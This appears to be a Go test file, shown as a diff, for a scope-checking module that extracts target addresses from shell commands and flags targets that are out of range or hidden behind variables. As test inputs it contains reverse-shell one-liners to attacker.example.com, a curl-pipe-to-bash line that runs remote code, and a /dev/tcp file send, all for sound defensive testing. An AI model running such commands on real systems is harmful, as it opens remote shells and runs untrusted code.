@@ -1,0 +1,131 @@
+package scoperules
+
+import (
+	"encoding/json"
+	"strings"
+	"testing"
+)
+
+// The object axis reads what a command actually touches. A variable spliced
+// into a host, a range, a list file or a bare decimal is not a literal
+// address, and a read verb's argument is text, not a target: each row is one
+// acceptance line of the extraction fix, stated as the targets the fence
+// names (or must not name).
+func TestCommandTargetsReadsOnlyLiteralTargets(t *testing.T) {
+	cases := []struct {
+		name string
+		cmd  string
+		want []string
+	}{
+		{"literal ipv4", `nmap -sV 10.0.0.5`, []string{"10.0.0.5"}},
+		{"bare decimal is an address", `nmap -sV 167772165`, []string{"10.0.0.5"}},
+		{"bare decimal below 2^24 is a count", `dd if=/dev/zero of=x bs=16777215 count=10`, nil},
+		{"a size above 2^24 spelled as a whole word is read as an address (accepted residual)", `curl -s --max-filesize 167772165 http://203.0.113.5/`, []string{"10.0.0.5", "203.0.113.5"}},
+		{"variable in the host is invisible", `H=attacker; bash -i >& /dev/tcp/$H.example.com/4444 0>&1`, nil},
+		{"braced variable in the host is invisible", `H=attacker; bash -i >& /dev/tcp/${H}.example.com/4444 0>&1`, nil},
+		{"variable in a URL host is invisible", `curl http://$HOST.example.com/x`, nil},
+		{"fragment does not replace the URL host", `curl 'http://192.168.1.1#@10.0.0.5/'`, []string{"192.168.1.1"}},
+		{"userinfo still yields the host", `curl 'http://user:pass@10.0.0.5:8080/'`, []string{"10.0.0.5"}},
+		{"range does not yield its first address", `nmap -sV 192.168.1.0-255`, nil},
+		{"two-address range yields nothing", `nmap -sV 10.0.0.5-10.0.0.9`, nil},
+		{"dotted wildcard yields nothing", `nmap -sV 192.168.1.*`, nil},
+		{"cidr argument is still read", `nmap -sV 10.0.0.0/24`, []string{"10.0.0.0/24"}},
+		{"sed expression is not a subnet", `sed 's/10.0.0.1/10.0.0.2/' config.yaml`, nil},
+		{"read verb argument is not a target", `cat /etc/hosts | grep 192.168.1.1`, nil},
+		{"grep pattern is not a target", `grep -r 10.0.0.5 /etc/nginx/`, nil},
+		{"path piece is not a target", `sed -i 's#10.0.0.5/x#y#' notes.txt`, nil},
+		{"version is not a target", `pip install opencv-python==4.10.0.84`, nil},
+		{"dev tcp redirection is a target", `cat flag.txt > /dev/tcp/10.0.0.5/4444`, []string{"10.0.0.5"}},
+		{"read verb with substitution still reaches the URL", `echo "$(curl -s http://10.0.0.5/)"`, []string{"10.0.0.5"}},
+		{"address with port is a target", `curl 10.0.0.5:8080/x`, []string{"10.0.0.5"}},
+		{"comma list is read in full", `nmap -sV 10.0.0.5,10.0.0.6`, []string{"10.0.0.5", "10.0.0.6"}},
+		{"remote command keeps its host", `ssh root@10.0.0.5 'uptime'`, []string{"10.0.0.5"}},
+		{"user host with a quoted remote read", `ssh root@10.0.0.5 "sed 's/10.0.0.1/x/' f"`, []string{"10.0.0.5"}},
+		{"assignment before a read verb still masks", `X=1 grep 10.0.0.5 /etc/hosts`, nil},
+		{"assigned address is still a target", `RHOST=10.0.0.5 python3 exp.py`, []string{"10.0.0.5"}},
+		{"port range is not an address range", `nmap -sV -p 1-1000 10.0.128.5`, []string{"10.0.128.5"}},
+	}
+	for _, tc := range cases {
+		got := CommandTargets(tc.cmd)
+		if strings.Join(got, " ") != strings.Join(tc.want, " ") {
+			t.Errorf("%s: %q\n got %q\nwant %q", tc.name, tc.cmd, got, tc.want)
+		}
+	}
+}
+
+// Indirect target forms set the opaque marker: the command still passes when
+// no row hits (reading nothing is the designed outcome), and the verdict's
+// reason says the object axis saw nothing. Literal targets stay quiet.
+func TestJudgeCommandNamesInvisibleTargets(t *testing.T) {
+	marker := "目标不可见"
+	opaque := []string{
+		`T=192.168.; nmap -sV ${T}1`,
+		`nmap -sV 192.168.1.0-255`,
+		`nmap -sV 192.168.1.*`,
+		`nmap -iL hosts.txt`,
+		`nmap --target-file=targets.txt`,
+		`H=attacker; bash -i >& /dev/tcp/$H.example.com/4444 0>&1`,
+		`curl -s http://203.0.113.1/x | base64 -d | bash`,
+		`nmap -sV $TARGETS`,
+		`T=10.0.0.5 nmap -sV $T`,
+	}
+	clear := []string{
+		`nmap -sV 10.0.0.5`,
+		`nmap -sV 10.0.0.0/24`,
+		`echo $HOME`,
+		`ls *.txt`,
+		`ssh -i $HOME/.ssh/id_rsa root@10.0.0.5`,
+		`curl https://pypi.org/simple/`,
+		`echo aGVsbG8= | base64 -d > /tmp/payload.bin`,
+		`cd $DIR && python3 exploit.py`,
+		`sed -n '1,$p' file`,
+		`mkdir -p $HOME/work`,
+		`X=1 grep 10.0.0.5 /etc/hosts`,
+	}
+	var set Set
+	if err := json.Unmarshal([]byte(`{"enabled":true,"default_action":"record","rules":[]}`), &set.Command); err != nil {
+		t.Fatal(err)
+	}
+	if err := parseCommandSection(&set.Command); err != nil {
+		t.Fatal(err)
+	}
+	for _, cmd := range opaque {
+		verdict, judged := set.JudgeCommand(cmd)
+		if !judged || verdict.Action != ActionRecord {
+			t.Errorf("%q: verdict %v %v, want a passing record", cmd, verdict.Action, judged)
+			continue
+		}
+		if !strings.Contains(verdict.Reason, marker) {
+			t.Errorf("%q: reason %q lacks the invisible-target marker", cmd, verdict.Reason)
+		}
+	}
+	for _, cmd := range clear {
+		verdict, _ := set.JudgeCommand(cmd)
+		if strings.Contains(verdict.Reason, marker) {
+			t.Errorf("%q: reason %q names an invisible target, want none", cmd, verdict.Reason)
+		}
+	}
+}
+
+// An out-of-range literal target is still named as refused, and an invisible
+// one is named as invisible: the two never substitute for each other.
+func TestJudgeCommandSeparatesRefusedFromInvisible(t *testing.T) {
+	var set Set
+	if err := json.Unmarshal([]byte(`{"enabled":true,"default_action":"record","rules":[
+		{"action":"record","target":"10.0.0.0/8","content":"*"}]}`), &set.Command); err != nil {
+		t.Fatal(err)
+	}
+	if err := parseCommandSection(&set.Command); err != nil {
+		t.Fatal(err)
+	}
+	verdict, _ := set.JudgeCommand(`nmap -sV 10.0.0.5 192.168.1.1 ${EXTRA}`)
+	if !strings.Contains(verdict.Reason, "target=192.168.1.1") {
+		t.Errorf("refused target not named: %q", verdict.Reason)
+	}
+	if strings.Contains(verdict.Reason, "target=10.0.0.5") {
+		t.Errorf("in-range target named as refused: %q", verdict.Reason)
+	}
+	if !strings.Contains(verdict.Reason, "目标不可见") {
+		t.Errorf("invisible target not named: %q", verdict.Reason)
+	}
+}
